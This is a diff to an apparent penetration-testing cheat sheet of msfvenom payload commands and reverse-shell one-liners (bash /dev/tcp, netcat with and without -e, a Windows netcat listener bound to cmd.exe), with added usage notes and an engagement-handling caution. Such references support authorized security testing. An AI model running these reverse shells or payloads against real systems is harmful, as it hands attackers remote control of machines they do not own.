@@ -10,7 +10,7 @@ Commands preserved from the original reference. Replace angle-bracket placeholde
 ```bash
 msfvenom -l payloads                                                                                 # list available payloads
 msfvenom -p <PAYLOAD> --list-options                                                                 # list required payload options
-msfvenom -p <PAYLOAD> -e <ENCODER> -f <FORMAT> -i <COUNT> LHOST=<LHOST> LPORT=<LPORT> -o <OUTPUT>    # encode payload output
+msfvenom -p <PAYLOAD> -e <ENCODER> -f <FORMAT> -i <COUNT> LHOST=<LHOST> LPORT=<LPORT> -o <OUTPUT>    # set encoder, output format, and iterations
 
 # Linux
 msfvenom -p linux/x86/meterpreter/reverse_tcp LHOST=<LHOST> LPORT=<LPORT> -f elf -o <PAYLOAD>.elf    # Linux x86 Meterpreter reverse shell
@@ -50,6 +50,8 @@ msfvenom -p windows/shell_reverse_tcp EXITFUNC=process LHOST=<LHOST> LPORT=<LPOR
 msfvenom -p windows/shell_reverse_tcp EXITFUNC=process LHOST=<LHOST> LPORT=<LPORT> -f c -e x86/fnstenv_mov -b "<BAD_CHARS>"                                    # C shellcode with fnstenv_mov encoder
 ```
 
+Use `--list formats` and `-l encoders` to check the formats and encoders available in the installed version. In `msfconsole`, `info payload/<PAYLOAD>` describes a payload and its options; see [Metasploit payload types](Metasploit.md#module-types-and-payloads) for staged and stageless behavior. `-b` is for avoiding bad characters required by a delivery or exploit constraint; encoding and repeated iterations are not a reliable antivirus-evasion method. Do not upload client or engagement-specific payloads to public scanning services unless the engagement explicitly permits sharing them with third parties.
+
 ## Bash
 
 ```bash
@@ -61,8 +63,11 @@ bash -c 'bash -i >& /dev/tcp/<LHOST>/<LPORT> 0>&1'    # bash reverse shell throu
 
 ```bash
 nc -e /bin/sh <LHOST> <LPORT>                                                                   # netcat reverse shell with -e
+nc.exe -nvlp <LPORT> -e cmd.exe                                                                # Windows listener attached to a command prompt
 mkfifo /tmp/shell; nc <LHOST> <LPORT> 0</tmp/shell | /bin/sh >/tmp/shell 2>&1; rm /tmp/shell    # netcat reverse shell without -e
 ```
+
+The `-e` option connects a program's standard input/output to the network connection. Netcat variants differ; check the installed implementation because some omit `-e`.
 
 ## Python
 
